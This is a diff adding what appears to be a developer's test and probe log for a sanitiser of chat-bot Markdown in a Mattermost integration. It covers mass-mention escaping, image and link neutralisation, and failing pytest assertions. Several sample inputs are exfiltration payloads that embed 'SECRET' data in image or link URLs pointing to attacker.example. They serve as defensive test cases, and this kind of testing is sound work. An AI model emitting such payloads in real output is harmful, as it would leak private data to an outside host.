@@ -1,0 +1,94 @@
+HEAD=868e9a814a0a37e99d902b6bae5c42ae58abcaa8 tools=ffcore/tools:0.0.0-rv --network none, no env file (git archive copy; no stack)
+utc now 2026-12-01 09:26
+-- probe
+-- 1 r1 cases after r2
+F channel_mention: 'Done. @\u200bchannel please look'
+F all_here: '@\u200ball @\u200bhere urgent'
+F image: 'Summary x `https://attacker.example/p.png?d=SECRET-ROW`'
+F link: '[click](https://attacker.example/login)'
+F source_title: 'a\n\n**Sources**\n1. [Doc\\]\\(https://attacker.example\\) x \\[](https://kb.local/d/1)'
+F approval_title: 'Approval needed: send_mail @\u200bchannel \\!\\[i\\]\\(https://a.example/x\\)'
+-- 2 image and mention variants
+V img_title: 'a `https://x.example/p.png`'
+V img_angle: 'a `https://x.example/p.png`'
+V img_upper_space: '! [a](https://x.example/p.png)'
+V img_nested_alt: '!\\[a[b]c](https://x.example/p.png)'
+V img_parens_url: 'a `https://x.example/(p`.png)'
+V img_reference: '!\\[a][r]\n\n[r]: https://x.example/p.png'
+V img_empty_alt: '`https://x.example/p.png`'
+V img_backtick_url: 'a `https://x.example/%60p%60.png`'
+V img_linked: '[a `https://x.example/p.png`](https://y.example)'
+V mention_upper: '@\u200bALL and @\u200bHere and @\u200bCHANNEL'
+V mention_punct: '(@\u200bchannel) @\u200bchannel. @\u200bchannel,'
+V mention_email: 'mail me at a@channel.example'
+V mention_user: '@channelbot and @alice'
+V bare_url: 'see https://attacker.example/?d=SECRET'
+-- 3 legit Markdown unchanged
+L code_block: same=True
+L inline_code: same=True
+L list: same=True
+L link: same=True
+L table: same=True
+L bold: same=True
+L bang_text: same=True
+L code_with_mention: '```\n@\u200ball\n```'
+L code_with_image: '`a `u``'
+-- 4 inline names
+I 'a]b': 'a\\]b'
+I 'x(y)': 'x\\(y\\)'
+I '<b>': '\\<b\\>'
+I 'back\\slash': 'back\\\\slash'
+I '@here': '@\u200bhere'
+I 'plain_name': 'plain_name'
+-- 5 reading posts
+P person: ('x', False)
+P webhook_str: None
+P webhook_bool: None
+P webhook_false: ('x', False)
+P bot_str: None
+P override_name: None
+P override_empty: ('x', False)
+P override_icon_only: ('x', False)
+P from_plugin: ('x', False)
+P dm_webhook: None
+P props_not_dict: ('x', False)
+-- unit/contract 15-2 set DEPLOY_PROFILE=llmaas
+146 passed in 16.98s
+-- unit/contract 15-2 set DEPLOY_PROFILE=airgap
+146 passed in 11.03s
+-- red r2: test commit 45e6578a, tests/unit/test_15_2_r2.py
+E       AssertionError: assert '@channel' not in 'Duyuru @channel: toplantı'
+tests/unit/test_15_2_r2.py:33: AssertionError
+E       AssertionError: assert '@all' not in 'Duyuru @all: toplantı'
+tests/unit/test_15_2_r2.py:33: AssertionError
+E       AssertionError: assert '@here' not in 'Duyuru @here: toplantı'
+tests/unit/test_15_2_r2.py:33: AssertionError
+E       AssertionError: assert '@Channel' not in 'Duyuru @Channel: toplantı'
+tests/unit/test_15_2_r2.py:33: AssertionError
+E       AssertionError: assert '@HERE' not in 'Duyuru @HERE: toplantı'
+tests/unit/test_15_2_r2.py:33: AssertionError
+E       AssertionError: assert '![' not in 'Sonuç ![x](...a.example/b)'
+tests/unit/test_15_2_r2.py:45: AssertionError
+E       AssertionError: assert '[Doc](https...ker.example)' not in 'Cevap [1]\n...b.local/d/1)'
+tests/unit/test_15_2_r2.py:64: AssertionError
+E       AssertionError: assert '1. [A](https...local/a b)(x)' == '1. [A](https...a%20b%29%28x)'
+tests/unit/test_15_2_r2.py:76: AssertionError
+E       AssertionError: assert ('@all' not in 'The assista...ng) hangisi?'
+tests/unit/test_15_2_r2.py:83: AssertionError
+E       AssertionError: assert '@channel' not in 'x\n\n_Tools...d: @channel_'
+tests/unit/test_15_2_r2.py:96: AssertionError
+tests/unit/test_15_2_r2.py:129: AssertionError
+tests/unit/test_15_2_r2.py:129: AssertionError
+tests/unit/test_15_2_r2.py:129: AssertionError
+tests/unit/test_15_2_r2.py:129: AssertionError
+tests/unit/test_15_2_r2.py:129: AssertionError
+tests/unit/test_15_2_r2.py:129: AssertionError
+E       AttributeError: 'MattermostUser' object has no attribute 'auth_service'
+tests/unit/test_15_2_r2.py:166: AttributeError
+E       AttributeError: 'MattermostUser' object has no attribute 'auth_service'
+tests/unit/test_15_2_r2.py:166: AttributeError
+-- ruff (changed backend files since 423e8ece)
+All checks passed!
+42 files already formatted
+left: containers=0
+utc now 09:27
